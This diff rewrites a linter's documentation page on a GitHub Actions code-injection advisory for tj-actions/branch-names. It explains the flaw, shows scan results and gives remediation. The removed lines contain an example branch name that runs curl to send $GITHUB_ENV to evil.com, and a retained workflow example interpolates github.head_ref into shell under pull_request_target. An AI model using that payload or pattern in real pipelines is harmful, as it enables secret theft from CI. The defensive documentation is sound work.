@@ -1,60 +1,37 @@
 ---
-title: "GHSA-8v8w-v8xg-79rf"
+title: "Branch Names: escaping after interpolation"
 weight: 13
 ---
 
-# GHSA-8v8w-v8xg-79rf: Code Injection via Unsanitized Branch Names in tj-actions/branch-names
+# GHSA-8v8w-v8xg-79rf: Branch Names: escaping after interpolation
 
-## Summary
+## Advisory
 
-| Field | Value |
-|-------|-------|
-| **Advisory ID** | GHSA-8v8w-v8xg-79rf |
-| **Package** | tj-actions/branch-names |
-| **Severity** | Critical (CVSS 9.3) |
-| **Vulnerability Type** | Code Injection (CWE-20) |
-| **Affected Versions** | < 7.0.7 (CVE-2023-49291), <= 8.2.1 (CVE-2025-54416) |
-| **Fixed Version** | v9.0.0 (addresses both CVE-2023-49291 and CVE-2025-54416) |
-| **Published** | 2024-01-30 |
-| **Advisory URL** | https://github.com/advisories/GHSA-8v8w-v8xg-79rf |
+tj-actions/branch-names interpolated branch-name contexts into shell source inside its composite action. Calling printf to escape the value after interpolation is too late: the shell has already parsed the inserted text.
 
-## Vulnerability Description
+The [GitHub Advisory Database record](https://github.com/advisories/GHSA-8v8w-v8xg-79rf) is the source for the affected versions and publication date below. Advisory severity is separate from sisakulint finding severity.
 
-The `tj-actions/branch-names` action (versions < 7.0.7) is vulnerable to code injection when branch names from `github.head_ref` or `github.base_ref` are referenced directly within the composite action's `action.yml` file without proper sanitization. This vulnerability affects workflows using the `pull_request_target` trigger, which executes with base repository privileges including access to secrets and write permissions.
+| Field | Advisory record |
+|---|---|
+| CVE | CVE-2023-49291 |
+| Advisory severity | critical |
+| Database publication | 2023-12-05 |
 
-**Technical Details:**
-- CVSS Score: 9.3/10 (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:H/A:N)
-- CWE-20: Improper Input Validation
-- EPSS: 1.212% (79th percentile probability of exploitation)
-- Attack Vector: Network-based, no privileges or user interaction required
-- Scope Change: Yes - can impact resources beyond the vulnerable component
+| Package | Affected versions | First patched version in this range |
+|---|---|---|
+| `tj-actions/branch-names` | `< 7.0.7` | `7.0.7` |
 
-**Attack Mechanism:**
-An attacker can create a branch with special characters like backticks, `$()`, or semicolons that have special meaning in shell contexts. The vulnerable code in the action directly references these values:
-```yaml
-echo "github.event.pull_request.head.ref: ${{ github.event.pull_request.head.ref }}"
-echo "github.head_ref: ${{ github.head_ref }}"
-```
+## How the vulnerability works
 
-**Example Attack:**
-A branch named ``main`curl -d @$GITHUB_ENV http://evil.com` `` would exfiltrate secrets when the workflow executes.
+Escaping has an order: a value must be handled as data before it is parsed as program text. If an expression is inserted directly into the shell command that calls an escaping function, the shell processes the inserted text first. The escaping function never gets an opportunity to neutralize code that has already changed that command.
 
-**The Fix (v7.0.7):**
-The security patch moves all GitHub context variables to environment variables:
-- Commit: 4923d1ca41f928c24f1c1b3af9daaadfb71e6337
-- Before: Direct interpolation in echo statements
-- After: Uses `env:` block then references shell variables
+Review the action's input boundary and its output contract separately. An output advertised for one shell is not automatically a safe JavaScript string, option list or command fragment. Upgrade the affected action, and keep later consumers from substituting its output into executable source.
 
-### Attack Scenario
+## Documentation example
 
-1. Attacker creates a malicious branch name: ``main`curl -d @$GITHUB_ENV http://evil.com` ``
-2. Opens a pull request targeting a repository with vulnerable workflow
-3. The `pull_request_target` workflow executes with elevated privileges
-4. The branch name is directly substituted into shell commands
-5. Attacker's injected commands execute, potentially exfiltrating secrets
+This simplified example is retained from the site’s earlier case study. It is not a complete checkout of the affected project or an exact copy of the advisory’s proof of concept. The result below applies only to this YAML.
 
-## Vulnerable Pattern
-
+<!-- sisakulint-case-example:start -->
 ```yaml
 on:
   pull_request_target:
@@ -80,118 +57,46 @@ jobs:
           TAG_NAME="release-${{ github.head_ref }}"
           echo "Would create tag: $TAG_NAME"
 ```
+<!-- sisakulint-case-example:end -->
 
-### Why This is Vulnerable
+## Reproduced result with v0.4.2
 
-- `${{ github.head_ref }}` is expanded before environment variable assignment
-- Shell interprets special characters and command substitution
-- No input sanitization or validation
-- Privileged context (`pull_request_target`) amplifies impact
+This is an offline scan of the single example above, saved as `.github/workflows/example.yml` in an otherwise empty directory. No repository facts, external action files, acceptance file or network access were supplied.
 
-## Safe Pattern
-
-```yaml
-on:
-  pull_request_target:
-    types: [opened, synchronize]
-
-jobs:
-  process-branch:
-    runs-on: ubuntu-latest
-    steps:
-      - name: Process branch name
-        env:
-          BRANCH_NAME: ${{ github.head_ref }}
-        run: |
-          # Safe: Use environment variable
-          echo "Processing branch: $BRANCH_NAME"
-
-          if [ "$BRANCH_NAME" != "" ]; then
-            echo "Branch validation passed"
-          fi
-
-      - name: Create tag
-        env:
-          HEAD_REF: ${{ github.head_ref }}
-        run: |
-          # Safe: Use environment variable
-          TAG_NAME="release-$HEAD_REF"
-          echo "Would create tag: $TAG_NAME"
+```sh
+sisakulint --root example-root --format json
 ```
 
-### Why This is Safe
+| Reported kind | Certainty | Severity | Locations |
+|---|---|---|---|
+| [code-injection]({{< ref "docs/rules/code-injection.md" >}}) · `controlled` | conditional | critical | 12:27, 22:33 |
+| [dangerous-triggers]({{< ref "docs/rules/dangerous-triggers.md" >}}) · `token-write` | conditional | high | 7:5 |
+| [permissions]({{< ref "docs/rules/permissions.md" >}}) · `unwritten` | conditional | high | 7:5 |
 
-- Environment variables prevent command expansion
-- GitHub Actions runtime handles escaping when setting env vars
-- Input is treated as literal string value
-- Special characters lose their shell meaning
+Exit code: **2**. Locations are `line:column` in the displayed example. `conditional` requires an unanswered fact; `inconclusive` means the scanner did not establish whether the reported location has the vulnerability. Neither means a confirmed exploit.
 
-## Detection in sisakulint
+The conditional results depend on these unanswered facts (JSON conditions from the report):
 
-### Expected Rules
+- `{"all":[{"eq":true,"query":{"kind":"repo.default-token-write"}},{"eq":true,"query":{"input_path":".github/workflows/example.yml","kind":"repo.pull-request-target-allowed"}}]}`
+- `{"eq":true,"query":{"input_path":".github/workflows/example.yml","kind":"repo.pull-request-target-allowed"}}`
+- `{"eq":true,"query":{"kind":"repo.default-token-write"}}`
 
-- **CodeInjectionCriticalRule** - Should detect direct usage of `github.head_ref`/`github.base_ref` in shell commands with `pull_request_target` trigger
+## Relationship to the advisory
 
-### Detection Result
+The affected implementation is inside an action or reusable workflow. An offline scan of a caller does not read that external implementation. [code-injection]({{< ref "docs/rules/code-injection.md" >}}) may identify related visible patterns, but generic trigger, permission and tag findings are not detection of this advisory’s underlying defect.
 
-```
-script/actions/advisory/GHSA-8v8w-v8xg-79rf-vulnerable.yaml:23:26: code injection (critical): "github.head_ref" is potentially untrusted and used in a workflow with privileged triggers. Avoid using it directly in inline scripts. Instead, pass it through an environment variable. See https://gh-intel.github.io/lint/docs/rules/codeinjectioncritical/ [code-injection-critical]
-script/actions/advisory/GHSA-8v8w-v8xg-79rf-vulnerable.yaml:34:32: code injection (critical): "github.head_ref" is potentially untrusted and used in a workflow with privileged triggers. Avoid using it directly in inline scripts. Instead, pass it through an environment variable. See https://gh-intel.github.io/lint/docs/rules/codeinjectioncritical/ [code-injection-critical]
-```
+The [known-vulnerable-actions]({{< ref "docs/rules/known-vulnerable-actions.md" >}}) rule is fact-dependent and is skipped by this default offline run. Use action/advisory facts or an online scan to evaluate version matches. A database match and a demonstrated exploit are different conclusions.
 
-### Analysis
+## Remediation
 
-| Detected | Rule | Category Match |
-|----------|------|----------------|
-| Yes | CodeInjectionCriticalRule | Yes |
+Use a patched release of the affected package listed above, then review the actual workflow and action inputs. Where attacker text is needed as data, pass it through an appropriate data interface rather than inserting it into shell or JavaScript source. Review the action’s implementation as well as the caller.
 
-sisakulint successfully detected both instances of code injection vulnerability:
-- Line 23: Direct usage of `github.head_ref` in shell variable assignment
-- Line 34: Direct usage of `github.head_ref` in string interpolation
+A rule appearing in a result does not imply an automatic fix is available. Consult the current rule page for its fix kinds and review requirements.
 
-The detection correctly identifies this as a **critical** vulnerability because it occurs in a workflow with `pull_request_target` trigger, which grants elevated privileges.
+## Sources and reproducibility
 
-Test files:
-- Vulnerable: `script/actions/advisory/GHSA-8v8w-v8xg-79rf-vulnerable.yaml`
-- Safe: `script/actions/advisory/GHSA-8v8w-v8xg-79rf-safe.yaml`
-
-### Verification Command
-
-```bash
-sisakulint script/actions/advisory/GHSA-8v8w-v8xg-79rf-vulnerable.yaml
-sisakulint script/actions/advisory/GHSA-8v8w-v8xg-79rf-safe.yaml
-```
-
-## Mitigation Strategies
-
-1. **Always Use Environment Variables** (Recommended)
-   - Pass all GitHub context values through the `env:` key
-   - This is the primary defense against code injection
-
-2. **Input Validation**
-   - Validate branch names against allowed patterns
-   - Example: `[[ "$BRANCH_NAME" =~ ^[a-zA-Z0-9/_-]+$ ]]`
-
-3. **Avoid Privileged Triggers**
-   - Use `pull_request` instead of `pull_request_target` when possible
-   - Limits the impact of successful injection
-
-4. **Update Actions**
-   - Upgrade to `tj-actions/branch-names@v9.0.0` or later
-   - Note: v8.2.1 and below are affected by CVE-2025-54416; only v9.0.0+ addresses both CVE-2023-49291 and CVE-2025-54416
-   - Use official actions that handle sanitization
-
-## References
-
-- GitHub Advisory: https://github.com/advisories/GHSA-8v8w-v8xg-79rf
-- Repository Security Advisory: https://github.com/tj-actions/branch-names/security/advisories/GHSA-8v8w-v8xg-79rf
-- Security Patch Commits:
-  - https://github.com/tj-actions/branch-names/commit/4923d1ca41f928c24f1c1b3af9daaadfb71e6337
-  - https://github.com/tj-actions/branch-names/commit/6c999acf206f5561e19f46301bb310e9e70d8815
-  - https://github.com/tj-actions/branch-names/commit/726fe9ba5e9da4fcc716223b7994ffd0358af060
-- tj-actions/branch-names Repository: https://github.com/tj-actions/branch-names
-- CVE: CVE-2023-49291
-- CWE-20: Improper Input Validation
-- GitHub Actions Security Hardening: https://docs.github.com/en/actions/security-guides/security-hardening-for-github-actions
-- Related sisakulint rules:
-  - [Code Injection Rule]({{< ref "../rules/codeinjectioncritical.md" >}})
+- [Primary advisory](https://github.com/advisories/GHSA-8v8w-v8xg-79rf)
+- [v0.4.2 README](https://github.com/gh-intel/sisakulint/blob/v0.4.2/README.md) and [migration guide](https://github.com/gh-intel/sisakulint/blob/v0.4.2/MIGRATION.md)
+- [Released code-injection implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/codeinjection.go)
+- [Released known-vulnerable-actions implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/knownvulnerableactions.go)
+- [Case-example methodology]({{< ref "docs/advisory/_index.md" >}}#reproducing-the-examples)
